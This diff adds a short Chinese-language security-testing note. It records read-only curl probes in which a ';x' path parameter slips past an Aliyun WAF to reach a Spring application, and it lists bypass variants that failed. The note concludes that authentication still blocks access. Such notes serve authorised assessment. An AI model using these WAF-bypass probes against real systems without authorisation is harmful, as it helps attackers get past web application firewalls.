@@ -1,0 +1,7 @@
+复现（只读）：
+curl --path-as-is -D- -o- http://<host>/route/auth/client/check/febs      # 405 2657B Aliyun WAF
+curl --path-as-is -D- -o- "http://<host>/route;x/auth/client/check/febs" # 401 0B 应用层
+curl --path-as-is -D- -o- "http://<host>/route;x/zzzartex91371"          # 43B 未找到该资源（与 /route/zzz 同）
+curl --path-as-is -D- -o- "http://<host>/route;x/login"                  # 43B 网关转发异常（与 /route/login 同）
+失败变体：/route/auth/./client、//route/auth/、%61uth、%2f、%252f、大小写、反斜杠、HTTP/1.0、绝对URI、Host 变体、X-Original-URL/X-Rewrite-URL 均仍 405/2657 或 43B。
+边界：绕过后若整族被前缀级 Spring Security 401（0B、无 WWW-Authenticate）则仍需凭据；随机 handler 与真实 handler 同构说明是前缀闸门而非业务可达。
